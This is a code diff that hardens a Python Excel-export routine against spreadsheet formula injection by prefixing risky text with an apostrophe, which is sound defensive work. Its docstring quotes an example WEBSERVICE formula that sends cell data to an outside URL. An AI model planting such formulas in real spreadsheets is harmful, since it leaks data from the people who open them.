@@ -28,6 +28,16 @@ def _sheet_name(name: str, used: set) -> str:
     return s
 
 
+def xl_text(v):
+    """Text going into a spreadsheet cell never starts a formula. openpyxl stores any string beginning with '=' as a
+    live formula, so a cell '=WEBSERVICE("http://..."&A1)' in an uploaded sheet came back out as one, and fired when the
+    export was opened. Text starting with = + - @ (or tab / CR) gets a leading apostrophe, which Excel shows as text.
+    Numbers, dates and the workbook's own formulas (written directly by dcf.py and comps.py) are untouched."""
+    if isinstance(v, str) and v[:1] in ("=", "+", "-", "@", "\t", "\r"):
+        return "'" + v
+    return v
+
+
 def number_format(fmt: str, cur: str = "USD") -> str:
     sym = {"INR": "₹", "USD": "$"}.get(cur, "")
     return {
@@ -52,13 +62,13 @@ def write_table(ws, table, start_row: int = 1) -> int:
     if not isinstance(df.index, pd.RangeIndex) or df.index.name:
         df = df.reset_index()
     r = start_row
-    ws.cell(row=r, column=1, value=table.name).font = Font(bold=True, size=12, color=NAVY)
+    ws.cell(row=r, column=1, value=xl_text(table.name)).font = Font(bold=True, size=12, color=NAVY)
     r += 1
     if table.note:
-        ws.cell(row=r, column=1, value=table.note).font = Font(italic=True, color=GREY)
+        ws.cell(row=r, column=1, value=xl_text(table.note)).font = Font(italic=True, color=GREY)
         r += 1
     for j, c in enumerate(df.columns, 1):
-        ws.cell(row=r, column=j, value=str(c))
+        ws.cell(row=r, column=j, value=xl_text(str(c)))
     style_header(ws, r, len(df.columns))
     r += 1
     for row in df.itertuples(index=False):
@@ -72,7 +82,7 @@ def write_table(ws, table, start_row: int = 1) -> int:
                 v = v.to_pydatetime()
             elif isinstance(v, (list, dict)):
                 v = str(v)
-            cell = ws.cell(row=r, column=j, value=v)
+            cell = ws.cell(row=r, column=j, value=xl_text(v))
             f = table.row_fmt.get(str(row[0])) if j > 1 and table.row_fmt else None
             f = f or table.fmt.get(col) or table.fmt.get("*")
             if f and isinstance(v, (int, float)) and not isinstance(v, bool):
@@ -94,22 +104,22 @@ def tables_to_excel(result, only: str | None = None) -> bytes:
     wb = Workbook()
     ws = wb.active
     ws.title = "Summary"
-    ws["A1"] = result.title
+    ws["A1"] = xl_text(result.title)
     ws["A1"].font = Font(bold=True, size=14, color=NAVY)
     ws["A2"] = f"Bonrein IB Suite · generated {date.today().isoformat()}"
     ws["A2"].font = Font(color=GREY)
     r = 4
     for m in result.metrics:
-        ws.cell(row=r, column=1, value=m["label"]).font = Font(bold=True)
-        cell = ws.cell(row=r, column=2, value=m["value"])
+        ws.cell(row=r, column=1, value=xl_text(m["label"])).font = Font(bold=True)
+        cell = ws.cell(row=r, column=2, value=xl_text(m["value"]))
         if isinstance(m["value"], (int, float)):
             cell.number_format = number_format(m.get("fmt", "num"), result.currency)
         if m.get("sub"):
-            ws.cell(row=r, column=3, value=m["sub"]).font = Font(color=GREY)
+            ws.cell(row=r, column=3, value=xl_text(m["sub"])).font = Font(color=GREY)
         r += 1
     for n in result.notes + result.warnings:
         r += 1
-        ws.cell(row=r, column=1, value=n)
+        ws.cell(row=r, column=1, value=xl_text(n))
     if result.disclaimer:
         ws.cell(row=r + 2, column=1, value="For educational and analytical use only. Not investment advice.").font = Font(italic=True, color=GREY)
     ws.column_dimensions["A"].width = 34
